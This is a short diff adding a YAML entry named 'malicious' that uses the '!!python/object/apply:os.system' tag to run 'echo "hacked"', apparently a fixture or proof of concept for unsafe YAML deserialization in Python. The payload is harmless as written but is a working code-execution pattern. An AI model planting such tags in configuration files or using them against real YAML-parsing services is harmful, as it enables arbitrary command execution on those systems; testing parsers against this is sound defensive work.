@@ -1,0 +1,3 @@
+
+malicious: !!python/object/apply:os.system
+  - 'echo "hacked"'
